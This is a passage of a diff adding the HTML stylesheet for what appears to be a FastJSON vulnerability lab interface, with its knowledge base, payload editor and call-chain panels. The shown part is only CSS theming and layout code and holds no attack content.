@@ -1,0 +1,1232 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<link rel="icon" type="image/svg+xml" href="/favicon.svg">
+<title>FastJSON 靶场 v2 · 知识库 + 复现</title>
+<style>
+/* ============================================================
+   设计令牌：完全沿用 1.0.0（FastJsonParty 集成版）原型
+   默认浅色（用户偏好），body.dark 切换为原型深色
+   ============================================================ */
+:root{
+  --bg:#f5f7fa;--text:#25343b;--heading:#1f2d33;--muted:#667b84;--muted-2:#78909c;
+  --header:rgba(255,255,255,.96);--panel:#ffffff;--panel-soft:#ffffff;--panel-subtle:#fbfdfe;
+  --panel-raised:#fbfdfe;--panel-head:#f7fafc;--input:#ffffff;--code:#ffffff;
+  --border:#d8e3e8;--border-soft:#d8e3e8;--border-strong:#b8ccd4;--shadow:#1f3a440a;
+  --primary:#007c91;--primary-hover:#008ca0;--primary-soft:#e1f7fb;--primary-border:#00a9c0;
+  --primary-text:#ffffff;--secondary:#e8eef1;--secondary-hover:#dce8ed;--secondary-text:#29424a;
+  --success:#247a43;--success-bg:#e9f8ef;--success-border:#b9e6c9;
+  --danger:#b64040;--danger-bg:#fff1f1;--danger-border:#f0c7c7;--danger-strong:#c0392b;
+  --warn:#7a5c12;--warn-bg:#fff8e5;--warn-border:#efd28b;--info:#1f6fb8;
+  --focus:#00a9c088;--focus-shadow:#00a9c017;--selection-bg:#b7ecf3;--selection-text:#123238;
+  --footer:#607d8b;--gadget-ok-bg:#e8f5e9;--gadget-ok:#247a43;--gadget-no-bg:#fff1f1;--gadget-no:#b64040;
+  color-scheme:light;
+}
+body.dark{
+  --bg:#0a0a0a;--text:#d0d0d0;--heading:#e0e0e0;--muted:#888;--muted-2:#667;
+  --header:#111;--panel:#111;--panel-soft:#0c1112;--panel-subtle:#0d0d0d;--panel-raised:#0b0d0e;
+  --panel-head:#10181b;--input:#0d0d0d;--code:#090909;
+  --border:#222;--border-soft:#242424;--border-strong:#33545a;--shadow:#0004;
+  --primary:#00e5ff;--primary-hover:#00c4d6;--primary-soft:#102529;--primary-border:#00e5ff66;
+  --primary-text:#0a0a0a;--secondary:#2a2a2a;--secondary-hover:#333;--secondary-text:#ccc;
+  --success:#75d99b;--success-bg:#10251c;--success-border:#244b37;
+  --danger:#d28a8a;--danger-bg:#261b1b;--danger-border:#543030;--danger-strong:#ff5555;
+  --warn:#f4d76b;--warn-bg:#211b0c;--warn-border:#5f4d22;--info:#7db7ff;
+  --focus:#00e5ff88;--focus-shadow:#00e5ff17;--selection-bg:#16414a;--selection-text:#dffaff;
+  --footer:#5f6d70;--gadget-ok-bg:#1a2e1a;--gadget-ok:#4caf50;--gadget-no-bg:#2e1a1a;--gadget-no:#ff5555;
+  color-scheme:dark;
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html,body{height:100%}
+body{font-family:'Segoe UI','PingFang SC',-apple-system,sans-serif;background:var(--bg);color:var(--text);
+  display:flex;flex-direction:column;overflow:hidden}
+/* 主内容区：与原型 .container 一致的内边距节奏 */
+.main{flex:1;min-height:0;display:flex;flex-direction:column;gap:10px;padding:12px 24px 6px}
+
+/* ---------- 顶栏：原型 .header 通栏长条 ---------- */
+.header{display:flex;align-items:center;gap:10px;background:var(--header);border-bottom:1px solid var(--border);
+  padding:12px 24px;flex:0 0 auto;position:sticky;top:0;z-index:100}
+.header .logo{color:var(--primary);font-size:15px;font-weight:700;display:flex;align-items:center;gap:8px;white-space:nowrap}
+.header .logo span{color:var(--muted);font-weight:400;font-size:12px}
+.sp{flex:1}
+
+/* ---------- 壁纸动态层：网格跟随光标的涟漪/亮度增强 ---------- */
+#wpFx{position:fixed;inset:0;width:100%;height:100%;display:block;pointer-events:none;z-index:0}
+/* 网格独立层：只做 translate3d 视差，GPU 合成，不触发整页重绘 */
+body::before{content:'';position:fixed;inset:-20px;pointer-events:none;z-index:0;
+  background-image:var(--wp-gridL);background-size:40px 40px;background-repeat:repeat;
+  transform:translate3d(var(--wp-px),var(--wp-py),0);will-change:transform}
+body.dark::before{background-image:var(--wp-gridBigD);background-size:56px 56px}
+body>.main,body>.footer{position:relative;z-index:1}
+
+/* ---------- 顶栏：当前 POC / Ready / GitHub 占位 ---------- */
+.hc-poc{display:inline-flex;align-items:center;gap:5px;font-size:11px;color:var(--muted);white-space:nowrap;
+  padding:3px 9px;border:1px solid var(--border);border-radius:999px;background:var(--panel-head)}
+.hc-poc strong{color:var(--heading);font-weight:700;max-width:180px;overflow:hidden;text-overflow:ellipsis}
+.hc-ready{display:inline-flex;align-items:center;font-size:11px;font-weight:700;color:var(--success);
+  padding:3px 9px;border:1px solid var(--success-border);border-radius:999px;background:var(--success-bg);white-space:nowrap}
+.hc-sep{width:1px;height:16px;background:var(--border);flex:0 0 auto}
+.gh-link{display:inline-flex;align-items:center;justify-content:center;width:28px;height:28px;border-radius:50%;
+  color:var(--muted);border:1px solid transparent;transition:all .14s ease;text-decoration:none;flex:0 0 auto}
+.gh-link:hover{color:var(--primary);background:var(--primary-soft);border-color:var(--primary-border)}
+
+/* ---------- 版本切换（原型 .runtime-switch/.runtime-select/.runtime-status） ---------- */
+.runtime-switch{display:flex;align-items:center;gap:7px;flex-wrap:wrap;justify-content:flex-end}
+.runtime-switch .rb-label{font-size:11px;color:var(--muted);font-weight:700;white-space:nowrap}
+.runtime-select{background:var(--input);border:1px solid var(--border-strong);border-radius:4px;color:var(--text);
+  font-family:Consolas,'Courier New',monospace;font-size:12px;padding:4px 8px;outline:none;min-width:0}
+.runtime-select:hover{border-color:var(--primary-border)}
+.runtime-select:focus{border-color:var(--primary-border);box-shadow:0 0 0 3px var(--focus-shadow)}
+/* 原型自定义下拉皮肤（.select-skin / .select-flyout / .select-option） */
+.select-skin{position:relative;display:inline-flex;min-width:190px;vertical-align:middle}
+.runtime-switch .select-skin{min-width:96px}
+.select-skin-button{width:100%;min-height:32px;display:flex;align-items:center;justify-content:space-between;gap:10px;
+  padding:7px 30px 7px 10px;border:1px solid var(--border-strong);border-radius:6px;background:var(--input);
+  color:var(--text);font-family:Consolas,'Courier New',monospace;font-size:12px;line-height:1.35;cursor:pointer;
+  text-align:left;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;
+  transition:border-color .16s ease,background-color .16s ease,color .16s ease,box-shadow .16s ease}
+.runtime-switch .select-skin-button{min-height:28px;padding:4px 24px 4px 8px;font-size:11px}
+.select-skin-button::after{content:'';position:absolute;right:12px;top:50%;width:7px;height:7px;
+  border-right:1px solid var(--muted);border-bottom:1px solid var(--muted);
+  transform:translateY(-65%) rotate(45deg);transition:transform .16s ease,border-color .16s ease}
+.select-skin-button:hover{border-color:var(--primary-border)}
+.select-skin.open .select-skin-button{border-color:var(--primary-border);box-shadow:0 0 0 2px var(--focus-shadow)}
+.select-skin.open .select-skin-button::after{border-color:var(--primary);transform:translateY(-35%) rotate(225deg)}
+.select-flyout{position:fixed;z-index:1000;min-width:180px;max-height:280px;overflow:auto;padding:5px;
+  border:1px solid var(--border);border-radius:8px;background:var(--panel);box-shadow:0 18px 42px var(--shadow);
+  opacity:0;transform:translateY(-4px) scale(.98);pointer-events:none;transition:opacity .14s ease,transform .14s ease}
+.select-flyout.open{opacity:1;transform:translateY(0) scale(1);pointer-events:auto}
+.select-option{display:block;width:100%;padding:7px 9px;border:0;border-radius:5px;background:transparent;
+  color:var(--text);font-size:12px;line-height:1.35;text-align:left;cursor:pointer;white-space:nowrap;
+  overflow:hidden;text-overflow:ellipsis}
+.select-option:hover,.select-option.active{background:var(--primary-soft);color:var(--primary)}
+.select-option.disabled{opacity:.45;cursor:not-allowed}
+.select-native-hidden{position:absolute!important;width:1px!important;height:1px!important;opacity:0!important;
+  pointer-events:none!important;clip:rect(0 0 0 0);clip-path:inset(50%)}
+.runtime-switch .runtime-select{max-width:112px}
+.runtime-status{font-size:11px;color:var(--muted);font-family:Consolas,monospace;min-width:96px;text-align:right;
+  white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:260px}
+.runtime-status.err{color:var(--danger)}
+
+/* ---------- 按钮（原型 .btn/.btn-primary） ---------- */
+.btn{font:inherit;padding:5px 14px;border:1px solid var(--border);border-radius:3px;font-size:12px;font-weight:600;
+  cursor:pointer;transition:all .12s;background:var(--secondary);color:var(--secondary-text)}
+.btn:hover{background:var(--secondary-hover);border-color:var(--border-strong)}
+.btn.primary{background:var(--primary);border-color:var(--primary);color:var(--primary-text)}
+.btn.primary:hover{background:var(--primary-hover);border-color:var(--primary-hover)}
+.btn.loading{pointer-events:none;opacity:.5}
+
+/* ---------- 版本徽章（原型 .badge） ---------- */
+.badge{display:inline-flex;align-items:center;gap:6px;background:var(--primary-soft);color:var(--primary);
+  padding:3px 12px;border-radius:4px;font-size:12px;font-family:Consolas,monospace;border:1px solid var(--primary-border);
+  white-space:nowrap}
+body.dark .badge{background:var(--primary-soft);border-color:var(--primary-border)}
+
+/* ---------- 主题按钮（原型 .theme-toggle） ---------- */
+.theme-toggle{width:32px;height:32px;padding:0;border-radius:50%;display:inline-flex;align-items:center;
+  justify-content:center;background:var(--panel-head);color:var(--primary);border:1px solid var(--border-strong);
+  font-size:15px;font-weight:800;line-height:1;box-shadow:0 4px 14px var(--shadow);transition:.16s ease;cursor:pointer}
+.theme-toggle:hover{background:var(--primary-soft);border-color:var(--primary-border);color:var(--primary);
+  transform:translateY(-1px)}
+.theme-toggle:focus-visible{outline:2px solid var(--focus);outline-offset:2px}
+
+/* ---------- 标签区（原型 .tabs-wrapper/.tab） ---------- */
+.tabs-wrap{display:flex;align-items:flex-start;gap:8px;flex:0 0 auto;padding-bottom:8px;
+  border-bottom:1px solid var(--border)}
+/* 默认单行；展开后完整显示（原型 .tab 视觉不变） */
+.tabs{display:flex;gap:6px;flex-wrap:wrap;flex:1;min-width:0;max-height:41px;overflow:hidden;
+  transition:max-height .22s ease}
+.tabs.expanded{max-height:640px;overflow:visible}
+/* 展开/收起：仅图标，置于标签区中部下方 */
+.tabs-toggle{display:flex;justify-content:center;flex:0 0 auto;margin:-2px 0 2px}
+.tabs-toggle button{width:30px;height:18px;display:inline-flex;align-items:center;justify-content:center;
+  border:1px solid var(--border);border-top:0;border-radius:0 0 8px 8px;background:var(--panel-head);
+  color:var(--primary);cursor:pointer;padding:0;transition:all .12s}
+.tabs-toggle button:hover{border-color:var(--primary-border);background:var(--primary-soft)}
+.tabs-toggle svg{width:12px;height:12px;transition:transform .2s ease}
+.tabs-toggle.open svg{transform:rotate(180deg)}
+.tab{padding:7px 11px;font-size:12px;cursor:pointer;color:var(--muted);border:1px solid var(--border);border-radius:999px;
+  background:var(--panel-head);transition:all .12s;white-space:nowrap;user-select:none;flex-shrink:0;
+  display:inline-flex;align-items:center}
+.tab:hover{color:var(--primary);border-color:var(--primary-border);background:var(--primary-soft)}
+.tab.active{color:var(--primary);border-color:var(--primary-border);background:var(--primary-soft);
+  box-shadow:0 0 0 1px var(--focus-shadow) inset;font-weight:600}
+.tab[draggable="true"]{cursor:grab}
+.tab.dragging{opacity:.35;cursor:grabbing}
+/* 不适用当前环境的标签：透明但仍可点击阅读 */
+.tab.na{opacity:.34;filter:saturate(.55)}
+.tab.na:hover{opacity:.62}
+.knav .item.na{opacity:.42}
+.knav .item.na:hover{opacity:.68}
+/* 版本可用性提示（对齐 1.0.0 的绿色 Available / 红色 Preview only） */
+.avail{margin:10px 0 10px;padding:7px 11px;border-radius:4px;font-size:12px;line-height:1.65;border:1px solid;font-weight:600}
+.avail.ok{background:#f0fbf5;border-color:#bfe6d3;color:#129a5a}
+.avail.na{background:#fff2f2;border-color:#f0c4c4;color:#c04040}
+body.dark .avail.ok{background:rgba(18,154,90,.14);border-color:rgba(18,154,90,.45);color:#5fd08d}
+body.dark .avail.na{background:rgba(192,64,64,.16);border-color:rgba(192,64,64,.5);color:#ff8a8a}
+.tab.dropbefore{box-shadow:-3px 0 0 0 var(--primary)}
+.tab.dropafter{box-shadow:3px 0 0 0 var(--primary)}
+.tab .grip{opacity:.4;margin-right:4px;font-size:10px;letter-spacing:-1px}
+.tab:hover .grip{opacity:.9}
+
+/* ---------- 分栏与面板（原型 .scenario/.poc-panel 卡片风格） ---------- */
+.split{flex:1;min-height:0;display:flex;gap:12px}
+.gutter{width:8px;flex:0 0 8px;cursor:col-resize;display:flex;align-items:center;justify-content:center}
+.gutter:before{content:'';width:3px;height:52px;border-radius:2px;background:var(--border)}
+.gutter:hover:before{background:var(--primary-border)}
+.pane{min-height:0;display:flex;flex-direction:column;background:var(--panel);border:1px solid var(--border);
+  border-radius:6px;overflow:hidden;position:relative;box-shadow:0 10px 28px var(--shadow)}
+.left{flex:0 0 56%}
+.right{flex:1}
+.panehd{display:flex;align-items:center;gap:8px;background:var(--panel-head);border-bottom:1px solid var(--border);
+  padding:9px 12px;font-size:12px;font-weight:700;color:var(--primary);flex:0 0 auto}
+.panehd .sub{font-weight:400;color:var(--muted);font-size:11px}
+
+/* ---------- 知识库目录（原型侧栏条目） ---------- */
+.kbody{flex:1;min-height:0;display:flex}
+.knav{width:210px;flex:0 0 210px;border-right:1px solid var(--border);overflow:auto;padding:8px;background:var(--panel-subtle)}
+.knav .item{border-radius:4px;padding:7px 8px;margin-bottom:2px;cursor:pointer;font-size:12px;color:var(--text);
+  border:1px solid transparent;transition:all .1s}
+.knav .item:hover{background:var(--primary-soft);border-color:var(--primary-border);color:var(--primary)}
+.knav .item.active{background:var(--primary-soft);border-color:var(--primary-border);color:var(--primary);font-weight:700}
+.knav .item small{display:block;color:var(--muted);font-size:10px;font-weight:400;margin-top:2px}
+.knav .item .lmark{float:right;color:var(--success);font-weight:800}
+.kbsearch{font:inherit;font-size:11px;border:1px solid var(--border-strong);border-radius:4px;padding:4px 8px;
+  background:var(--input);color:var(--text);width:150px;margin-left:8px;outline:none}
+.kbsearch:focus{border-color:var(--primary-border);box-shadow:0 0 0 3px var(--focus-shadow)}
+
+/* ---------- 文章 ---------- */
+.article{flex:1;min-height:0;overflow:auto;padding:14px 18px;position:relative;background:var(--panel)}
+.article h1{font-size:17px;color:var(--heading);margin-bottom:8px;font-weight:700}
+.article h2{font-size:13px;margin:14px 0 6px;color:var(--primary);font-weight:700}
+.article h3{font-size:12.5px;margin:11px 0 5px;color:var(--heading);font-weight:700}
+.article h4{font-size:12px;margin:9px 0 4px;color:var(--heading);font-weight:700}
+.article p{font-size:12px;line-height:1.7;margin-bottom:6px}
+.article ul{margin:4px 0 8px 18px;font-size:12px;line-height:1.7}
+.article code{font-family:Consolas,'Courier New',monospace;font-size:11px;background:var(--panel-head);
+  border:1px solid var(--border);border-radius:3px;padding:0 4px;color:var(--primary)}
+.article .codeblock{position:relative;margin:8px 0;border:1px solid var(--border);border-radius:6px;overflow:hidden;background:var(--code)}
+.article .codeblock .lang{display:block;font-size:10px;font-weight:700;letter-spacing:.5px;color:var(--muted);
+  background:var(--panel-head);border-bottom:1px solid var(--border);padding:3px 10px;text-transform:uppercase}
+.article .codeblock .copycode{position:absolute;top:2px;right:10px;font-size:10px;font-weight:700;color:var(--muted);
+  cursor:pointer;user-select:none}
+.article .codeblock .copycode:hover{color:var(--primary)}
+.article .codeblock pre{margin:0;border:0;border-radius:0;background:var(--code);color:var(--text);
+  padding:10px 12px;overflow:auto;font-size:11px;line-height:1.6;
+  font-family:Consolas,'Courier New',monospace}
+.article pre code{background:none;color:inherit;padding:0;border:0}
+body.dark .article .codeblock pre{color:var(--text)}
+
+/* ---------- 学习进度：内嵌知识库标题栏，作为顶部状态指示 ---------- */
+.kb-panehd{position:relative;overflow:visible}
+.kb-prog{display:inline-flex;align-items:center;gap:6px;margin-left:auto;cursor:pointer;user-select:none;
+  padding:2px 6px;border-radius:4px;transition:background .12s}
+.kb-prog:hover{background:var(--primary-soft)}
+.kb-prog-track{display:inline-block;width:62px;height:6px;border-radius:999px;background:var(--border-soft);
+  overflow:hidden;vertical-align:middle}
+.kb-prog-fill{display:block;height:100%;width:0;background:var(--primary);border-radius:999px;transition:width .3s ease}
+.kb-prog-num{font-size:11px;font-family:Consolas,'Courier New',monospace;color:var(--muted);white-space:nowrap}
+.kb-prog-num b{color:var(--primary);font-weight:800}
+.kb-panehd.kb-open .kb-prog{background:var(--primary-soft)}
+.kb-progress-cats{display:none;position:fixed;width:320px;z-index:1200;
+  background:var(--panel);border:1px solid var(--border);border-radius:6px;box-shadow:0 14px 34px var(--shadow);
+  padding:10px 12px;max-height:300px;overflow:auto}
+.kb-panehd.kb-open .kb-progress-cats{display:block}
+.kb-cat{display:grid;grid-template-columns:1fr 52px;gap:4px 8px;align-items:center;margin-bottom:7px}
+.kb-cat:last-child{margin-bottom:0}
+.kb-cat-name{font-size:11px;color:var(--text);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.kb-cat-num{font-size:10px;font-family:Consolas,'Courier New',monospace;color:var(--muted);text-align:right}
+.kb-cat-track{grid-column:1/-1;height:4px;border-radius:999px;background:var(--border-soft);overflow:hidden;opacity:.75}
+.kb-cat-fill{display:block;height:100%;width:0;background:var(--primary-border);border-radius:999px;transition:width .3s ease}
+.kb-cat.done .kb-cat-name,.kb-cat.done .kb-cat-num{color:var(--success)}
+.kb-cat.done .kb-cat-fill{background:var(--success)}
+/* 专家模式端点说明：可折叠（默认收起） */
+.expert-doc{border:1px solid var(--border);border-radius:6px;background:var(--panel-subtle);overflow:hidden}
+.expert-doc-head{display:flex;align-items:center;gap:8px;padding:6px 10px;cursor:pointer;user-select:none;
+  font-size:11px;font-weight:700;color:var(--primary);background:var(--panel-head);transition:background .12s}
+.expert-doc-head:hover{background:var(--primary-soft)}
+.expert-doc-title{letter-spacing:.2px}
+.expert-doc-arrow{margin-left:auto;font-size:13px;line-height:1;color:var(--muted);
+  transition:transform .18s ease,color .12s;display:inline-block}
+.expert-doc.open .expert-doc-arrow{transform:rotate(90deg);color:var(--primary)}
+.expert-doc-body{display:none;padding:0}
+.expert-doc.open .expert-doc-body{display:block}
+.expert-doc .codeblock{border:0;border-radius:0}
+
+/* 专家模式常驻说明：md 代码块风格 */
+.expert .codeblock{position:relative;margin:0;border:1px solid var(--border);border-radius:6px;overflow:hidden;background:var(--code)}
+.expert .codeblock .lang{display:block;font-size:10px;font-weight:700;letter-spacing:.5px;color:var(--muted);
+  background:var(--panel-head);border-bottom:1px solid var(--border);padding:3px 10px;text-transform:uppercase}
+.expert .codeblock pre{margin:0;border:0;border-radius:0;background:var(--code);color:var(--text);
+  padding:9px 11px;overflow:auto;font-size:11px;line-height:1.65;white-space:pre;
+  font-family:Consolas,'Courier New',monospace}
+.expert .codeblock pre code{background:none;border:0;padding:0;color:inherit;font-size:inherit}
+
+/* ---------- 文章表格（字段分列，逐条核对） ---------- */
+.article .table-wrap{margin:10px 0;border:1px solid var(--border);border-radius:6px;overflow:auto;background:var(--panel)}
+.article table{width:100%;border-collapse:collapse;font-size:12px;line-height:1.55}
+.article table thead th{background:var(--panel-head);color:var(--primary);font-weight:700;font-size:11px;
+  letter-spacing:.2px;text-align:left;padding:8px 10px;border-bottom:1px solid var(--border);white-space:nowrap}
+.article table tbody td{padding:7px 10px;border-bottom:1px solid var(--border-soft);color:var(--text);vertical-align:top}
+.article table tbody tr:last-child td{border-bottom:0}
+.article table tbody tr:nth-child(even){background:var(--panel-subtle)}
+.article table tbody tr:hover{background:var(--primary-soft)}
+.article table td:first-child{font-family:Consolas,'Courier New',monospace;color:var(--heading);white-space:nowrap}
+.article table code{font-size:11px}
+.article blockquote{margin:8px 0;padding:7px 12px;border-left:3px solid var(--primary-border);background:var(--panel-subtle);
+  border-radius:0 4px 4px 0;color:var(--muted);font-size:11.5px;line-height:1.6}
+
+/* ---------- 元信息（原型 .meta-item） ---------- */
+.meta{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:12px}
+.meta .m{font-size:11px;padding:2px 8px;border-radius:3px;background:var(--panel-head);border:1px solid var(--border);
+  color:var(--muted)}
+.learnbar{display:flex;align-items:center;gap:8px;margin-bottom:10px;flex-wrap:wrap}
+/* 已学按钮：复用原型 .btn.primary（未学=白底，已学=主色蓝） */
+.chainbtn{position:absolute;top:10px;right:14px;font-size:11px;font-weight:700;color:var(--primary-text);
+  background:var(--primary);border:none;border-radius:3px;padding:5px 11px;cursor:pointer;z-index:2}
+.chainbtn:hover{background:var(--primary-hover)}
+
+/* ---------- 调用链面板 ---------- */
+.chainmask{position:absolute;inset:0;background:rgba(10,25,30,.30);display:none;z-index:5}
+.chainmask.show{display:block}
+.chainpanel{position:absolute;inset:8px;background:var(--panel);border:1px solid var(--border);border-radius:6px;
+  display:flex;flex-direction:column;overflow:hidden;z-index:6;box-shadow:0 18px 42px var(--shadow)}
+.chainhd{display:flex;align-items:center;gap:8px;background:var(--panel-head);border-bottom:1px solid var(--border);
+  padding:9px 12px;font-size:12px;font-weight:700;color:var(--primary)}
+.chainbody{flex:1;min-height:0;display:flex}
+.ctree{width:280px;flex:0 0 280px;border-right:1px solid var(--border);overflow:auto;padding:8px;background:var(--panel-subtle)}
+.clay{font-size:10px;color:var(--muted);font-weight:800;margin:8px 5px 3px;letter-spacing:.3px}
+.cnode{border:1px solid var(--border);border-radius:4px;padding:6px 8px;margin-bottom:4px;font-size:11px;
+  background:var(--panel-head);cursor:pointer;line-height:1.45;word-break:break-all;overflow-wrap:anywhere;
+  color:var(--text);transition:all .1s}
+.cnode:hover{border-color:var(--primary-border);background:var(--primary-soft)}
+.cnode b{color:var(--primary);font-size:10px;display:block;margin-bottom:1px;font-weight:700}
+.cnode.active{border-color:var(--primary-border);background:var(--primary-soft)}
+.cnode.sink{border-color:var(--success-border);background:var(--success-bg)}
+.cnode.sink b{color:var(--success)}
+.cdetail{flex:1;min-width:0;overflow:auto;padding:12px}
+.cdetail .crumb{font-family:Consolas,'Courier New',monospace;font-size:11px;color:var(--primary);
+  background:var(--panel-head);border:1px solid var(--border);border-radius:4px;padding:5px 9px;margin-bottom:8px;
+  word-break:break-all}
+.cdetail pre{background:var(--code);color:var(--text);border-radius:4px;padding:10px;border:1px solid var(--border);
+  font-size:11px;line-height:1.55;overflow:auto;white-space:pre;font-family:Consolas,'Courier New',monospace}
+body.dark .cdetail pre{color:var(--text)}
+.cdetail table{width:100%;border-collapse:collapse;font-size:11px;margin-top:8px}
+.cdetail th,.cdetail td{border:1px solid var(--border);padding:5px 7px;text-align:left;vertical-align:top}
+.cdetail th{background:var(--panel-head);color:var(--primary);font-weight:700}
+.cdetail .desc{font-size:11.5px;line-height:1.6;color:var(--text);margin-top:8px}
+
+/* ---------- 右侧模式栏 ---------- */
+.rpane{flex:1;min-height:0;display:flex;flex-direction:column}
+.modebar{display:flex;gap:6px;padding:8px 10px;border-bottom:1px solid var(--border);background:var(--panel-head);
+  align-items:center;flex-wrap:wrap}
+.tab.btn-mode{font-size:12px;padding:5px 12px;border:1px solid var(--border);border-radius:999px;background:var(--panel);
+  color:var(--muted);cursor:pointer;transition:all .12s;text-decoration:none}
+.tab.btn-mode:hover{color:var(--primary);border-color:var(--primary-border);background:var(--primary-soft)}
+.tab.btn-mode.active{background:var(--primary-soft);border-color:var(--primary-border);color:var(--primary);font-weight:700}
+.bizhint{font-size:11px;color:var(--muted);background:var(--panel-subtle);border-bottom:1px solid var(--border);
+  padding:6px 10px;line-height:1.6}
+/* 业务页导航：与模式切换栏分开，只在「业务场景」视图内出现 */
+.biznav{display:flex;gap:6px;padding:7px 10px;border-bottom:1px solid var(--border);
+  background:var(--panel);align-items:center;flex-wrap:wrap}
+.biznav-lbl{font-size:11px;color:var(--muted);font-weight:700;white-space:nowrap;margin-right:2px}
+.biznav .tab.btn-mode{font-size:11px;padding:4px 10px}
+.view{flex:1;min-height:0;display:none;flex-direction:column}
+.view.active{display:flex}
+iframe{flex:1;border:0;width:100%;background:var(--panel)}
+
+/* ---------- 专家模式 ---------- */
+.expert{padding:10px 12px;overflow:auto;display:flex;flex-direction:column;gap:8px;flex:1;min-height:0}
+textarea.payload{width:100%;min-height:150px;background:var(--code);border:1px solid var(--border);border-radius:4px;
+  color:var(--text);font-family:Consolas,'Courier New',monospace;font-size:11px;line-height:1.5;padding:8px 9px;
+  resize:vertical;outline:none}
+body.dark textarea.payload{color:var(--text)}
+textarea.payload:focus{border-color:var(--primary-border);box-shadow:0 0 0 3px var(--focus-shadow)}
+.response-box{border:1px solid var(--border);border-radius:4px;background:var(--panel-subtle);padding:8px 10px;
+  font-size:11px;white-space:pre-wrap;max-height:200px;overflow:auto;color:var(--text);
+  font-family:Consolas,'Courier New',monospace}
+.compat-note{display:inline-block;font-size:11px;font-weight:700;border-radius:3px;padding:2px 9px}
+.compat-note.ok{display:inline-block;background:var(--success-bg);border:1px solid var(--success-border);color:var(--success);border-radius:3px;padding:2px 9px;font-size:11px;font-weight:700}
+.compat-note.no{display:inline-block;background:var(--warn-bg);border:1px solid var(--warn-border);color:var(--warn);border-radius:3px;padding:2px 9px;font-size:11px;font-weight:700}
+.compat-note.chain{display:inline-block;background:var(--primary-soft);border:1px solid var(--primary-border);color:var(--primary);border-radius:3px;padding:2px 9px;font-size:11px;font-weight:700}
+.meta-item{display:inline-block;font-size:10px;border:1px solid var(--border);border-radius:3px;padding:1px 7px;
+  color:var(--muted);background:var(--panel-head);margin:2px 3px 0 0}
+
+/* ---------- 页脚（原型 .footer / .footer-session / .footer-runtime） ---------- */
+.footer{display:flex;flex-wrap:wrap;justify-content:center;align-items:center;gap:10px 22px;color:var(--footer);
+  font-size:11px;flex:0 0 auto;padding:8px 24px 10px;border-top:1px solid var(--border);background:var(--panel-subtle)}
+.footer-session,.footer-runtime{display:inline-flex;align-items:center;gap:8px;flex-wrap:nowrap;white-space:nowrap}
+.footer-session .num{color:var(--primary);font-weight:800}
+.footer-session button{font:inherit;cursor:pointer;border:1px solid var(--border);background:var(--panel-head);
+  color:var(--primary);border-radius:6px;padding:3px 10px;font-size:11px;line-height:1.4}
+.footer-session button:hover{border-color:var(--primary-border);background:var(--primary-soft)}
+.footer-runtime span{color:var(--muted)}
+.footer-runtime strong{color:var(--primary);font-weight:800}
+.footer-sep{width:1px;height:12px;background:var(--border);flex:0 0 auto}
+
+/* ---------- 写文件清理面板：直接复用原型 .poc-panel / .encoder-* / .jsp-lock-warning ---------- */
+.poc-panel{border:1px solid var(--border);background:var(--panel-subtle);border-radius:6px;padding:10px;margin-top:10px}
+.poc-panel-head{display:flex;align-items:center;justify-content:space-between;margin-bottom:8px;color:var(--primary);
+  font-size:11px;font-weight:700;text-transform:uppercase}
+.poc-panel-head span:last-child{color:var(--muted-2);font-weight:500;text-transform:none}
+.encoder-field{display:flex;flex-direction:column;gap:5px}
+.encoder-field.full{grid-column:1/-1}
+.encoder-field label{font-size:11px;color:var(--muted);font-weight:700}
+.encoder-output{width:100%;background:var(--input);border:1px solid var(--border-strong);border-radius:4px;color:var(--text);
+  font-family:Consolas,'Courier New',monospace;font-size:12px;padding:9px 10px;outline:none;resize:vertical;line-height:1.45;
+  min-height:160px}
+.encoder-output:focus{border-color:var(--primary-border);box-shadow:0 0 0 3px var(--focus-shadow)}
+.encoder-hint{font-size:11px;color:var(--muted);line-height:1.5;margin-top:8px;word-break:break-all}
+.jsp-write-actions{display:flex;gap:6px;flex-wrap:wrap;margin:8px 0 0}
+.jsp-lock-warning{margin-top:10px;padding:9px 10px;border:1px solid var(--warn-border);border-radius:7px;
+  background:var(--warn-bg);color:var(--warn);font-size:11px;line-height:1.55}
+.jsp-lock-warning strong{color:var(--warn);font-weight:700}
+
+/* ===================== 壁纸：亮色=A 雾面网格 / 暗色=B 赛博棱镜（纯 CSS 渐变 + 内联 SVG，无位图、零额外请求） ===================== */
+:root{
+  --wp-gridD:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='40' height='40'%3E%3Cpath d='M40 0H0V40' fill='none' stroke='%237fe9ff' stroke-opacity='0.07'/%3E%3C/svg%3E");
+  --wp-gridL:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='40' height='40'%3E%3Cpath d='M40 0H0V40' fill='none' stroke='%23007c91' stroke-opacity='0.10'/%3E%3C/svg%3E");
+  --wp-gridBigD:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='56' height='56'%3E%3Cpath d='M56 0H0V56' fill='none' stroke='%237fe9ff' stroke-opacity='0.05'/%3E%3C/svg%3E");
+  --wp-noiseD:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='140' height='140'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='2' stitchTiles='stitch'/%3E%3CfeColorMatrix type='saturate' values='0'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.06'/%3E%3C/svg%3E");
+  --wp-noiseL:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='140' height='140'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='2' stitchTiles='stitch'/%3E%3CfeColorMatrix type='saturate' values='0'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.04'/%3E%3C/svg%3E");
+  --wp-scan:repeating-linear-gradient(0deg,rgba(127,233,255,.05) 0,rgba(127,233,255,.05) 1px,transparent 1px,transparent 4px);
+}
+/* 亮色壁纸（原型 body.theme-light） */
+body{
+  --wp-px:0px;--wp-py:0px;
+  background-color:#eef3fa!important;
